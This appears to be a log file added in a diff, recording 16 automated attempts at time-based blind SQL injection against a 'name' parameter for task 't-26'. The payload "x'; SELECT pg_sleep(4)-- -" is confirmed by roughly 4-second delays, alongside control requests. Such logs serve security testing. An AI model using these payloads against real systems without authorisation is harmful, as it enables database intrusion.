@@ -1,0 +1,22 @@
+{
+  "task": "t-26",
+  "count": 16,
+  "attempts": [
+    {"seq": 1, "phase": "RECON", "param": "name", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 24, "length": 9, "verdict": "Baseline"},
+    {"seq": 2, "phase": "CONFIRM", "param": "name", "payload": "x'; SELECT pg_sleep(4)-- -", "method": "GET", "status": 200, "elapsedMs": 4030, "length": 9, "verdict": "Confirmed"},
+    {"seq": 3, "phase": "CONFIRM", "param": "name", "payload": "' AND SLEEP(0)-- -", "method": "GET", "status": 200, "elapsedMs": 30, "length": 12, "verdict": "Control"},
+    {"seq": 4, "phase": "CONFIRM", "param": "name", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 19, "length": 9, "verdict": "Baseline"},
+    {"seq": 5, "phase": "CONFIRM", "param": "name", "payload": "x'; SELECT pg_sleep(4)-- -", "method": "GET", "status": 200, "elapsedMs": 4023, "length": 9, "verdict": "Confirmed"},
+    {"seq": 6, "phase": "CONFIRM", "param": "name", "payload": "' AND SLEEP(0)-- -", "method": "GET", "status": 200, "elapsedMs": 28, "length": 12, "verdict": "Control"},
+    {"seq": 7, "phase": "CONFIRM", "param": "name", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 25, "length": 9, "verdict": "Baseline"},
+    {"seq": 8, "phase": "CONFIRM", "param": "name", "payload": "x'; SELECT pg_sleep(4)-- -", "method": "GET", "status": 200, "elapsedMs": 4025, "length": 9, "verdict": "Confirmed"},
+    {"seq": 9, "phase": "CONFIRM", "param": "name", "payload": "' AND SLEEP(0)-- -", "method": "GET", "status": 200, "elapsedMs": 32, "length": 12, "verdict": "Control"},
+    {"seq": 10, "phase": "CONFIRM", "param": "name", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 24, "length": 9, "verdict": "Baseline"},
+    {"seq": 11, "phase": "CONFIRM", "param": "name", "payload": "x'; SELECT pg_sleep(4)-- -", "method": "GET", "status": 200, "elapsedMs": 4029, "length": 9, "verdict": "Confirmed"},
+    {"seq": 12, "phase": "CONFIRM", "param": "name", "payload": "' AND SLEEP(0)-- -", "method": "GET", "status": 200, "elapsedMs": 31, "length": 12, "verdict": "Control"},
+    {"seq": 13, "phase": "CONFIRM", "param": "name", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 23, "length": 9, "verdict": "Baseline"},
+    {"seq": 14, "phase": "CONFIRM", "param": "name", "payload": "x'; SELECT pg_sleep(4)-- -", "method": "GET", "status": 200, "elapsedMs": 4025, "length": 9, "verdict": "Confirmed"},
+    {"seq": 15, "phase": "CONFIRM", "param": "name", "payload": "' AND SLEEP(0)-- -", "method": "GET", "status": 200, "elapsedMs": 25, "length": 12, "verdict": "Control"},
+    {"seq": 16, "phase": "CONFIRM", "param": "name", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 23, "length": 9, "verdict": "Baseline"}
+  ]
+}
